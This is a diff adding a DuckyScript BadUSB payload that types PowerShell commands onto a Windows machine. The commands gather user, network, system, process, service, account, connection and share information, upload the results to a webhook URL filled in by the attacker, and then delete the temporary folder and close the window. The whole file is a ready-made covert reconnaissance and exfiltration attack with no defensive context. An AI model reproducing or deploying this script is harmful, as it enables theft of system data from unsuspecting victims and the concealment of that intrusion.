@@ -1,0 +1,89 @@
+rem Made by Zghostnme
+GUI r
+DELAY 500
+STRING powershell
+ENTER
+DELAY 1000
+STRING $webhookUrl = "<webhook here>"
+ENTER
+DELAY 1000
+STRING New-Item -Path "C:\temp" -ItemType Directory
+ENTER
+DELAY 1250
+STRING whoami | Out-File -FilePath C:\temp\sysdiagnostic.txt -Append
+ENTER
+DELAY 500
+STRING ipconfig | Out-File -FilePath C:\temp\sysdiagnostic.txt -Append
+ENTER
+DELAY 1000
+STRING systeminfo | Out-File -FilePath C:\temp\sysdiagnostic.txt -Append
+ENTER
+DELAY 3000
+STRING gps | Out-File -FilePath C:\temp\sysdiagnostic.txt -Append
+ENTER
+DELAY 2000
+STRING gsv | Out-File -FilePath C:\temp\sysdiagnostic.txt -Append
+ENTER
+DELAY 2000
+STRING Get-LocalUser | Out-File -FilePath C:\temp\sysdiagnostic.txt -Append
+ENTER
+DELAY 1000
+STRING Get-NetTCPConnection | Out-File -FilePath C:\temp\sysdiagnostic.txt -Append
+ENTER
+DELAY 3000
+STRING Get-WmiObject Win32_Share | Out-File -FilePath C:\temp\sysdiagnostic.txt -Append
+ENTER
+DELAY 1000
+STRING Get-Content "\temp\sysdiagnostic.txt" | ConvertTo-Json | Out-File "\temp\sysdiagnostic.json" -Encoding UTF8
+ENTER
+DELAY 1000
+STRING $filePath  = "C:\temp\sysdiagnostic.json"
+ENTER
+DELAY 1000
+STRING $boundary = [guid]::NewGuid().ToString()
+ENTER
+DELAY 1000
+STRING $LF = "`r`n"
+ENTER
+DELAY 1000
+STRING $fileContent = Get-Content $filePath -Raw
+ENTER
+DELAY 1000
+STRING $body = (
+SHIFT ENTER
+STRING "--$boundary$LF" +
+SHIFT ENTER
+STRING "Content-Disposition: form-data; name=`"payload_json`"$LF$LF" +
+SHIFT ENTER
+STRING "{""content"":""sysdiagnostic.json attached""}$LF" +
+SHIFT ENTER
+STRING "--$boundary$LF" +
+SHIFT ENTER
+STRING "Content-Disposition: form-data; name=`"file`"; filename=`"sysdiagnostic.json`"$LF" +
+SHIFT ENTER
+STRING "Content-Type: application/json$LF$LF" +
+SHIFT ENTER
+STRING "$fileContent$LF" +
+STRING "--$boundary--$LF"
+SHIFT ENTER
+STRING )
+ENTER
+DELAY 1000
+STRING Invoke-RestMethod `
+SHIFT ENTER
+STRING     -Uri $webhookUrl `
+SHIFT ENTER
+STRING -Method Post `
+SHIFT ENTER
+STRING -ContentType "multipart/form-data; boundary=$boundary" `
+SHIFT ENTER
+STRING -Body $body
+ENTER
+DELAY 1000
+STRING rmdir C:\temp
+ENTER
+DELAY 1000
+STRING Y
+ENTER
+DELAY 1000
+ALT F4
